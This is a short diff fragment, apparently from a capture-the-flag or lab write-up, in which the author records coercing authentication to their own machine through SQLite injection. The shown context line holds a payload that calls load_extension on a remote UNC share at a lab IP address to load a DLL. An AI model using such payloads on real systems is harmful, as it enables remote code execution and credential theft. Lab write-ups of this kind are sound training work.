@@ -251,3 +251,4 @@ SELECT load_extension('\\10.10.14.183\test','DllMain');
 
 So i coerced auth to my machine and it shows the app is running as `web` but this hash also does not crack!
 
+But this also tells me that `load_extension` is allowe
